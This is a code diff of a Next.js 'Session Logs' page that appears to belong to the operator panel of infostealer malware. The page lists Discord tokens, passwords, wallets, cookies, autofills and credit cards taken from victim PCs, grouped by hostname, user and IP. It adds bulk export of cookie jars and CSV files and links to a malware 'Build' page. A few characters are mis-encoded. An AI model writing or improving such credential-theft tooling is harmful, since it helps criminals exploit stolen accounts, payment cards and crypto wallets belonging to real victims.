@@ -1,6 +1,6 @@
 import Link from "next/link";
 import {
-  Cookie, CreditCard, Download, FileSearch, FormInput, Hammer, KeyRound, LayoutGrid, RefreshCw,
+  ArrowDown, Cookie, MessageSquare, CreditCard, Download, FileSearch, FormInput, Hammer, KeyRound, LayoutGrid, RefreshCw,
   ScrollText, Search, Wallet,
 } from "lucide-react";
 import { requireUser } from "@/lib/auth-helpers";
@@ -9,6 +9,7 @@ import { Badge } from "@/components/ui/badge";
 import { Button } from "@/components/ui/button";
 import { EmptyState } from "@/components/ui/empty-state";
 import { LogsTable, type LogRow } from "@/components/logs/logs-table";
+import { GroupedTable, ExportButton } from "@/components/logs/grouped-table";
 import { isMasked, fakeCookies, canManage } from "@/lib/visibility";
 import { cn } from "@/lib/utils";
 import { dataOwnerId } from "@/lib/operator";
@@ -18,15 +19,25 @@ export const metadata = { title: "Session Logs" };
 export const dynamic = "force-dynamic";
 
 const TABS = [
-  { key: "hits", label: "Hits", icon: LayoutGrid, tone: "text-cyan-300" },
-  { key: "discord", label: "Discord", icon: KeyRound, tone: "text-violet-300" },
-  { key: "passwords", label: "Passwords", icon: KeyRound, tone: "text-rose-300" },
-  { key: "wallets", label: "Wallets", icon: Wallet, tone: "text-amber-300" },
-  { key: "cookies", label: "Cookies", icon: Cookie, tone: "text-emerald" },
-  { key: "autofills", label: "Autofills", icon: FormInput, tone: "text-sky-300" },
-  { key: "creditcards", label: "Cards", icon: CreditCard, tone: "text-orange-300" },
-  { key: "keywords", label: "Keywords", icon: ScrollText, tone: "text-teal-300" },
+  { key: "hits", label: "Hits", icon: LayoutGrid },
+  { key: "discord", label: "Discord Tokens", icon: MessageSquare },
+  { key: "passwords", label: "Passwords", icon: KeyRound },
+  { key: "wallets", label: "Wallets", icon: Wallet },
+  { key: "cookies", label: "Cookies", icon: Cookie },
+  { key: "autofills", label: "Autofills", icon: FormInput },
+  { key: "creditcards", label: "Credit Cards", icon: CreditCard },
+  { key: "keywords", label: "Keywords", icon: ScrollText },
 ] as const;
+
+const TAB_UNIT: Record<string, string> = {
+  cookies: "COOKIE FILES",
+  passwords: "PASSWORDS",
+  discord: "TOKENS",
+  wallets: "WALLETS",
+  autofills: "AUTOFILLS",
+  creditcards: "CARDS",
+  keywords: "KEYWORDS",
+};
 
 const PAGE_SIZE = 20;
 type Params = Promise<{ tab?: string; q?: string; time?: string; page?: string }>;
@@ -100,8 +111,8 @@ export default async function LogsPage({ searchParams }: { searchParams: Params 
     db.logEntry.findMany({
       where,
       orderBy: { createdAt: "desc" },
-      skip: tab === "hits" && !masked ? 0 : (requestedPage - 1) * pageSize,
-      take: tab === "hits" && !masked ? 0 : pageSize,
+      skip: 0,
+      take: tab === "hits" && !masked ? 0 : 12000,
       include: {
         session: {
           select: {
@@ -127,10 +138,8 @@ export default async function LogsPage({ searchParams }: { searchParams: Params 
   ]);
 
   const counts = new Map(grouped.map((g) => [g.category, g._count._all]));
-  const totalPages = Math.max(1, Math.ceil(total / pageSize));
-  const page = Math.min(requestedPage, totalPages);
 
-  const sessionIds = [...new Set(rawRows.map((r) => r.sessionId))];
+  const sessionIds = [...new Set([...rawRows.map((r) => r.sessionId), ...hitSessions.map((s) => s.id)])];
   const related = sessionIds.length
     ? await db.logEntry.groupBy({
         by: ["sessionId", "category"],
@@ -140,6 +149,33 @@ export default async function LogsPage({ searchParams }: { searchParams: Params 
     : [];
   const wallets = new Map(related.filter((r) => r.category === "wallets").map((r) => [r.sessionId, r._count._all]));
   const apps = new Map(related.filter((r) => r.category === "hits").map((r) => [r.sessionId, r._count._all]));
+
+  // Grouped view: one row per PC with how many files it has for the active tab.
+  const perSession = new Map<string, { count: number; preview: string; lastAt: Date }>();
+  for (const r of rawRows) {
+    const d = r.data as Record<string, unknown>;
+    const preview = String(d.domain ?? d.url ?? d.website ?? d.name ?? d.field ?? d.login ?? d.value ?? "").slice(0, 60);
+    const cur = perSession.get(r.sessionId);
+    if (cur) cur.count += 1;
+    else perSession.set(r.sessionId, { count: 1, preview, lastAt: r.createdAt });
+  }
+  const groupedRows = [...perSession.entries()]
+    .map(([sessionId, info]) => {
+      const s = rawRows.find((r) => r.sessionId === sessionId)!.session;
+      return {
+        sessionId,
+        hostname: s.hostname,
+        user: s.user,
+        ip: s.ip,
+        count: info.count,
+        preview: info.preview,
+        lastAt: info.lastAt.toISOString(),
+      };
+    })
+    .sort((a, b) => b.lastAt.localeCompare(a.lastAt));
+  const totalCaptures = groupedRows.reduce((sum, r) => sum + r.count, 0);
+  const totalPages = Math.max(1, Math.ceil((tab === "hits" ? total : groupedRows.length || total) / pageSize));
+  const page = Math.min(requestedPage, totalPages);
 
   const rows: LogRow[] = rawRows.map((r) => ({
     id: r.id,
@@ -160,8 +196,8 @@ export default async function LogsPage({ searchParams }: { searchParams: Params 
     createdAt: s.lastSeen.toISOString(),
     data: { hostname: s.hostname, user: s.user, ip: s.ip, os: s.os },
     session: s,
-    wallets: 0,
-    apps: 0,
+    wallets: wallets.get(s.id) ?? 0,
+    apps: apps.get(s.id) ?? 0,
   }));
 
   // Masked tenants see only the five newest real cookies, never the archive.
@@ -200,48 +236,38 @@ export default async function LogsPage({ searchParams }: { searchParams: Params 
 
   return (
     <div className="mx-auto max-w-[1500px]">
-      <div className="mb-4 flex flex-wrap items-start justify-between gap-3">
-        <div>
-          <div className="mb-1 font-mono text-[9.5px] uppercase tracking-[0.16em] text-faint">
-            Captured data
-          </div>
-            <h1 className="text-[26px] font-semibold tracking-[-0.03em] sm:text-[30px]">
-              Logs
-            </h1>
-          <p className="mt-1 text-[11.5px] text-muted">
-            {masked
-              ? "Deine 5 neuesten Cookies pro Client."
-              : `${total.toLocaleString("en-US")} Treffer · ${counts.get("cookies") ?? 0} Cookies gesamt`}
-          </p>
-        </div>
-        <div className="flex flex-wrap items-center gap-1.5">
-          <Button asChild variant="primary" size="sm" className="h-8 px-2.5 sm:px-3">
+      <div className="mb-3 flex flex-wrap items-center justify-between gap-2">
+        <p className="text-[11.5px] text-muted">
+          {masked
+            ? "Deine 5 neuesten Cookies pro Client."
+            : `${total.toLocaleString("en-US")} Sessions · ${counts.get("cookies") ?? 0} Cookies gesamt`}
+        </p>
+        <div className="flex items-center gap-1">
+          <Button asChild variant="ghost" size="icon-sm" title="Archiv herunterladen">
             <a href={`/api/export/all${q ? `?q=${encodeURIComponent(q)}` : ""}`}>
-              <Download className="size-3.5" /> <span className="hidden sm:inline">{masked ? "Cookies" : "Archiv"}</span>
+              <Download />
             </a>
           </Button>
-          <Button asChild variant="secondary" size="sm" className="h-8 px-2.5 sm:px-3">
+          <Button asChild variant="ghost" size="icon-sm" title="Cookie-Jar">
             <a href="/api/cookies/export">
-              <Cookie className="size-3.5" /> <span className="hidden sm:inline">Jar</span>
+              <Cookie />
             </a>
           </Button>
-          <Button asChild variant="secondary" size="sm" className="h-8 px-2.5 sm:px-3">
-            <a
-              href={`/api/logs/export?tab=${tab}&format=csv${q ? `&q=${encodeURIComponent(q)}` : ""}${time !== "all" ? `&time=${time}` : ""}`}
-            >
-              <span className="text-[10px] font-semibold">CSV</span>
+          <Button asChild variant="ghost" size="icon-sm" title="CSV">
+            <a href={`/api/logs/export?tab=${tab}&format=csv${q ? `&q=${encodeURIComponent(q)}` : ""}${time !== "all" ? `&time=${time}` : ""}`}>
+              <span className="font-mono text-[9px] font-bold">CSV</span>
             </a>
           </Button>
-          <Button asChild variant="secondary" size="sm" className="h-8 px-2.5 sm:px-3">
+          <Button asChild variant="ghost" size="icon-sm" title="Build">
             <Link href="/build">
-              <Hammer className="size-3.5" /> <span className="hidden sm:inline">Build</span>
+              <Hammer />
             </Link>
           </Button>
         </div>
       </div>
 
       <div
-        className="-mx-1 flex items-center gap-1.5 overflow-x-auto px-1 pb-1 scrollbar-none sm:mx-0 sm:flex-wrap sm:overflow-visible sm:px-0"
+        className="-mx-1 flex items-center gap-1 overflow-x-auto px-1 pb-2 scrollbar-none sm:mx-0 sm:flex-wrap sm:gap-1.5 sm:overflow-visible sm:px-0"
         role="tablist"
         aria-label="Log categories"
       >
@@ -255,40 +281,47 @@ export default async function LogsPage({ searchParams }: { searchParams: Params 
               aria-selected={active}
               href={href({ tab: t.key, page: undefined })}
               className={cn(
-                "flex h-8 shrink-0 items-center gap-1.5 rounded-full border px-2.5 text-[10.5px] font-medium transition-colors sm:h-9 sm:px-3.5 sm:text-[11.5px]",
+                "flex h-9 shrink-0 items-center gap-2 rounded-[7px] border px-3 text-[12px] font-semibold transition-colors",
                 active
-                  ? "border-white/15 bg-white/[0.07] text-ink"
-                  : "border-border bg-card text-muted hover:border-white/15 hover:text-ink",
-                locked && "opacity-70",
+                  ? "border-white/15 bg-white/[0.08] text-ink"
+                  : "border-transparent text-muted hover:bg-white/[0.04] hover:text-ink",
+                locked && "opacity-60",
               )}
             >
-              <t.icon className={cn("size-3", active ? t.tone : "text-faint")} />
+              <t.icon className="size-3.5 text-faint" />
               {t.label}
-              <span className={cn("rounded-full px-1.5 py-0.5 text-[9px] font-semibold", active ? "bg-white/10 text-ink" : "bg-[#18211C] text-faint")}>
-                {locked ? <Lock className="size-2" /> : (counts.get(t.key) ?? 0)}
+              <span className="rounded-[4px] bg-white/[0.07] px-1.5 py-0.5 font-mono text-[10px] font-semibold text-muted">
+                {locked ? <Lock className="size-2.5" /> : (counts.get(t.key) ?? 0)}
               </span>
             </Link>
           );
         })}
       </div>
 
-      <div className="mt-3 flex flex-wrap items-center gap-2">
-        <form className="flex flex-1 flex-wrap items-center gap-2" action="/logs">
+      <div className="rounded-[10px] border border-border bg-[#0A0A0A] p-2.5">
+        <form className="flex flex-wrap items-center gap-2" action="/logs">
           <input type="hidden" name="tab" value={tab} />
-          <div className="relative min-w-[200px] flex-1">
+          <div className="relative min-w-[180px] flex-1">
             <Search className="pointer-events-none absolute left-3 top-1/2 size-3.5 -translate-y-1/2 text-faint" />
             <input
               name="q"
               defaultValue={q}
-              placeholder="Hostname, User, IP…"
-              className="h-9 w-full rounded-input border border-border bg-[#0B100D] pl-9 pr-3 text-[11.5px] outline-none focus:ring-2 focus:ring-emerald/40"
+              placeholder="Search hostname, user, IP�"
+              className="h-9 w-full rounded-input border border-border bg-black pl-9 pr-3 text-[12px] outline-none focus:border-[#3a3a3a]"
               aria-label="Search logs"
             />
           </div>
-          <div className="flex h-9 items-center gap-0.5 rounded-input border border-border bg-card p-0.5">
+          <div className="flex items-center gap-1">
             {[["today", "Today"], ["week", "Week"], ["all", "All"]].map(([v, l]) => (
-              <Link key={v} href={href({ time: v, page: undefined })} className={cn("rounded px-2.5 py-1 text-[10.5px] font-medium", time === v ? "bg-[#1C2A23] text-ink" : "text-muted hover:text-ink")}>
-                {l}
+              <Link
+                key={v}
+                href={href({ time: v, page: undefined })}
+                className={cn(
+                  "flex h-9 items-center gap-1 rounded-[6px] border px-2.5 text-[11.5px] font-medium",
+                  time === v ? "border-white/15 bg-white/[0.07] text-ink" : "border-border text-muted hover:text-ink",
+                )}
+              >
+                <ArrowDown className="size-3" /> {l}
               </Link>
             ))}
           </div>
@@ -298,7 +331,7 @@ export default async function LogsPage({ searchParams }: { searchParams: Params 
       <div className="mt-3 overflow-hidden rounded-card border border-border bg-card">
         <div className="flex items-center justify-between gap-2 border-b border-border px-3 py-2 text-[10px] text-muted">
           <span className="flex min-w-0 items-center gap-2 truncate">
-            <span className="size-1.5 shrink-0 rounded-full bg-emerald" />
+            <span className="size-1.5 shrink-0 rounded-full bg-white" />
             <span className="truncate">{(masked ? displayRows.length : total).toLocaleString("en-US")} results</span>
             {masked ? <Badge variant="emerald">newest 5</Badge> : null}
           </span>
@@ -314,16 +347,44 @@ export default async function LogsPage({ searchParams }: { searchParams: Params 
           </span>
         </div>
 
-        {displayRows.length === 0 ? (
+        {displayRows.length === 0 && (tab === "hits" ? hitSessions.length === 0 : groupedRows.length === 0) ? (
           <EmptyState
             icon={FileSearch}
             title="No logs to show."
-            description="Create a build, run it on a test PC, then refresh — or adjust your filters."
+            description="Create a build, run it on a test PC, then refresh � or adjust your filters."
             action="Build"
             href="/build"
           />
+        ) : tab === "hits" && !masked ? (
+          <GroupedTable
+            unit="APPS"
+            rows={hitSessions.map((s) => ({
+              sessionId: s.id,
+              hostname: s.hostname,
+              user: s.user,
+              ip: s.ip,
+              count: apps.get(s.id) ?? 0,
+              preview: [s.os, s.browser, s.version].filter(Boolean).join(" � "),
+              lastAt: s.lastSeen.toISOString(),
+            }))}
+          />
         ) : (
-          <LogsTable rows={displayRows} canManage={canManage(user)} filter={{ category: tab, q, time }} />
+          <>
+            <div className="flex flex-wrap items-center justify-between gap-2 border-b border-border px-5 py-3 text-[11.5px] text-muted">
+              <span>{totalCaptures.toLocaleString("en-US")} {TAB_UNIT[tab] ?? "files"} across {groupedRows.length.toLocaleString("en-US")} logs</span>
+              <span className="flex items-center gap-2">
+                <span className="font-mono text-[10px] text-faint">page {page}/{totalPages}</span>
+                <ExportButton
+                  href={tab === "cookies" ? "/api/cookies/export" : `/api/logs/export?tab=${tab}&format=csv${q ? `&q=${encodeURIComponent(q)}` : ""}${time !== "all" ? `&time=${time}` : ""}`}
+                  label={tab === "cookies" ? "Export All" : "Export CSV"}
+                />
+              </span>
+            </div>
+            <GroupedTable
+              unit={TAB_UNIT[tab] ?? "FILES"}
+              rows={groupedRows.slice((page - 1) * pageSize, page * pageSize)}
+            />
+          </>
         )}
 
         {!masked && totalPages > 1 ? (
